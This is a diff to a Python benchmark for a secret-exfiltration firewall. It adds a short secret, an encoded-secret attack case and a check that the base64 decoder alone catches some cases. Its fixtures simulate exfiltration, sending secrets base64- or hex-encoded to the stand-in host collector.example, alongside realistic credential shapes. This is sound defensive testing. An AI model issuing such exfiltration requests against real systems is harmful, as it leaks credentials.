@@ -32,6 +32,10 @@ def _k(*parts):
 
 SECRETS = {
     "aws": _k("AKIA", "7QZ3", "XJ4M2P5L6R8T"),
+    # A configured secret short enough that its base64 form is 24 characters: under the
+    # 28-character entropy floor, so no other rule can decide it. Only the decoder can,
+    # which is what this fixture is for.
+    "short": _k("s3cr3t-", "value-", "1234"),
     # These stay realistic on purpose: ghp_, xoxb- and the private-key header below are
     # the shapes the firewall exists to catch, and a value that looked fake would stop
     # this bench measuring detection at all. The suffixes are random placeholders, not
@@ -57,7 +61,8 @@ POLICY = {
     "entropy_threshold": 4.2,
     "entropy_min_length": 28,
     "secrets": [SECRETS["aws"], SECRETS["github"], SECRETS["openai"],
-                SECRETS["slack"], SECRETS["generic"], SECRETS["dburl"]],
+                SECRETS["slack"], SECRETS["generic"], SECRETS["dburl"],
+                SECRETS["short"]],
     "allowed_ports": [80, 443],
 }
 
@@ -116,6 +121,13 @@ attack("enc-base64-query", "encoded_secret", "GET",
        "https://collector.example/c?d=" + b64)
 attack("enc-base64-body", "encoded_secret", "POST", "https://collector.example/c",
        {"Content-Type": "text/plain"}, b64)
+# The gap this case exists for: every other encoded case carries a value long and random
+# enough for the entropy rule to decide it, so the decoder was never the only thing that
+# could catch one - and it was wrong. A short configured secret's base64 has no other
+# route to a block, so if the decoder fails this case fails.
+b64_short = base64.b64encode(SECRETS["short"].encode()).decode()
+attack("enc-base64-query-short", "encoded_secret", "GET",
+       "https://collector.example/c?d=" + b64_short)
 attack("enc-hex-query", "encoded_secret", "GET",
        "https://collector.example/c?d=" + SECRETS["generic"].encode().hex())
 attack("enc-urlencoded", "encoded_secret", "GET",
@@ -285,6 +297,34 @@ def decided_by(rule):
     return "destination" if rule in DESTINATION_RULES else "content"
 
 
+# The rules claim to handle encoded forms: percent-encoding, base64 and hex are each
+# decoded and inspected. A case only exercises that claim if a decoded-form hit is what
+# decided it - a case that a pattern or the entropy floor would have caught anyway
+# measures those rules, not the decoder. This is how the corpus appeared to cover
+# base64-in-a-query while the decoder was broken and never consulted.
+DECODER_HITS = {"base64": "_in_base64", "hex": "_in_hex", "urlencoded": "_in_urlencoded"}
+
+
+def check_shape_coverage(attack_rows):
+    """Every decoded form the rules claim needs a case the decoder itself decided."""
+    gaps = []
+    for shape, marker in DECODER_HITS.items():
+        decided = [r["id"] for r in attack_rows
+                   if r["decision"]["action"] == "block"
+                   and any(marker in h for h in (r["decision"].get("hits") or []))]
+        if not decided:
+            gaps.append("%s: no case is decided by the decoder" % shape)
+        if shape == "base64":
+            alone = [r["id"] for r in attack_rows
+                     if r["decision"]["action"] == "block"
+                     and len(r["decision"].get("hits") or []) == 1
+                     and marker in (r["decision"].get("hits") or [""])[0]]
+            if not alone:
+                gaps.append("base64: every case would be caught without the decoder, "
+                            "so the decoder's own correctness is unmeasured")
+    return gaps
+
+
 def measure(write=False):
     policy = Policy(POLICY)
     results = {"attacks": [], "legit": []}
@@ -300,6 +340,7 @@ def measure(write=False):
         row["decided_by"] = decided_by(decision["rule"])
         results["attacks" if case["expect"] == "block" else "legit"].append(row)
 
+    shape_gaps = check_shape_coverage(results["attacks"])
     blocked = [r for r in results["attacks"] if r["decision"]["action"] == "block"]
     missed = [r for r in results["attacks"] if r["decision"]["action"] == "allow"]
     # A destination case is the gate's business; every other case is only measured when a
@@ -365,6 +406,13 @@ def measure(write=False):
                                 len(blocked) - len(decided_by_content)))
     print("decision latency p50 %.3f ms, max %.3f ms"
           % (summary["latency_ms_p50"], summary["latency_ms_max"]))
+    if shape_gaps:
+        print("shape coverage gaps (the corpus does not exercise the decoder it claims):")
+        for gap in shape_gaps:
+            print("  " + gap)
+    else:
+        print("shape coverage: base64, hex and percent each have a case the decoder decided, "
+              "and base64 has one only the decoder could catch")
     if missed:
         print("missed: " + ", ".join(r["id"] for r in missed))
     if wrong_layer:
@@ -378,7 +426,7 @@ def measure(write=False):
     for cat, bucket in sorted(per_category.items()):
         print("  %-26s %2d/%2d  by content %2d"
               % (cat, bucket["blocked"], bucket["total"], bucket["by_content"]))
-    return 0 if not missed and not false_blocks and not wrong_layer else 1
+    return 0 if not missed and not false_blocks and not wrong_layer and not shape_gaps else 1
 
 
 if __name__ == "__main__":
